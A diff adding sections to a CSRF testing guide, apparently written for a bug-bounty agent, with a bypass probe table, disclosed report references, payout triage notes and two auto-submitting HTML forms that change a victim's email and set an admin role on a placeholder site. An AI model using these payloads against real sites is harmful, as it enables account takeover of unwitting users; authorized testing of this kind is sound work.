@@ -196,6 +196,64 @@ Cross-site request forgery abuses ambient authority (cookies, HTTP auth) across 
 6. Always try method overrides and parser differentials
 7. Combine with clickjacking when visual confirmations block CSRF
 
+## Probe → signal
+
+First check whether the session cookie is even sent cross-site:
+`Set-Cookie: ...; SameSite=Lax` (default in Chromium when unset) blocks
+cross-site POST, `SameSite=None; Secure` allows it. Lax still allows top-level
+**GET** navigations.
+
+| Probe | Vulnerable signal |
+|---|---|
+| Replay the state-changing request with the CSRF token removed | 2xx and state changed |
+| Token from **your** session in the victim's request | accepted — token not bound to session |
+| Empty token, `token=` / `token[]=` / wrong length | accepted — presence-only check |
+| Switch method: POST → GET (`?param=value`) or `_method=POST` | action performed via GET (works under SameSite=Lax as a top-level navigation) |
+| Content type `application/json` → `text/plain` body `{"a":1}` or form-encoded | JSON endpoint accepts a "simple" content type → no preflight → forgeable |
+| Remove/alter `Origin` and `Referer` (`<meta name="referrer" content="no-referrer">`) | check skipped when header absent |
+| Referer contains allowed host as substring (`https://attacker.tld/?target.com`) | weak referer validation |
+| Login CSRF: force login into attacker's account | victim's later actions (saved cards, uploads) land in attacker's account; chains with self-XSS |
+| OAuth connect / account-linking without `state` | victim account linked to attacker identity → ATO (`account_takeover`) |
+| GraphQL over GET or form content type | mutations forgeable |
+| WebSocket handshake without Origin check | CSWSH (`protocols/websocket`) |
+
+## PoC templates
+
+```html
+<!-- form POST, auto-submit -->
+<form action="https://target.com/api/email" method="POST">
+  <input name="email" value="attacker@evil.tld">
+</form><script>document.forms[0].submit()</script>
+
+<!-- JSON body via text/plain (needs a server that parses it as JSON) -->
+<form action="https://target.com/api/settings" method="POST" enctype="text/plain">
+  <input name='{"role":"admin","x":"' value='"}'>
+</form><script>document.forms[0].submit()</script>
+```
+
+Test the PoC in the browser tool, logged in as your victim account, from a
+different origin (your listener host).
+
+## Real-world patterns
+
+`search_disclosed_reports(query="csrf <action>", vuln_class="csrf")`:
+
+- Shopify #807924 — CSRF connecting PayPal as payment provider.
+- HackerOne #1727221 — improper CSRF token validation exposing linked accounts; #170552 — Slack integration setup without CSRF protection.
+- Khan Academy #419891, #442901 — CSRF leading to account takeover of social-login accounts.
+- Logitech #1046630 — OAuth CSRF bypass with a null byte in `state`.
+- X/Periscope #583987 — CSRF through a mobile deep link.
+
+## Proof standard (Baz)
+
+- Hosted PoC page + browser-tool run as the victim (second account): the state change visible in the victim's account afterwards.
+- Cookie attributes (`SameSite`) and the absent/ignored token shown in the captured request.
+
+## Triage reality
+
+- Rejected: logout CSRF, CSRF on non-sensitive actions (newsletter, language), forms already protected by `SameSite=Lax/Strict` cookies with no GET path, login CSRF without a chain.
+- Paid: email/password/2FA change, payment/payout settings, OAuth linking, admin actions, data deletion.
+
 ## Summary
 
 CSRF is eliminated only when state changes require a secret the attacker cannot supply and the server verifies the caller's origin. Tokens and Origin checks must hold across methods, content-types, and transports.
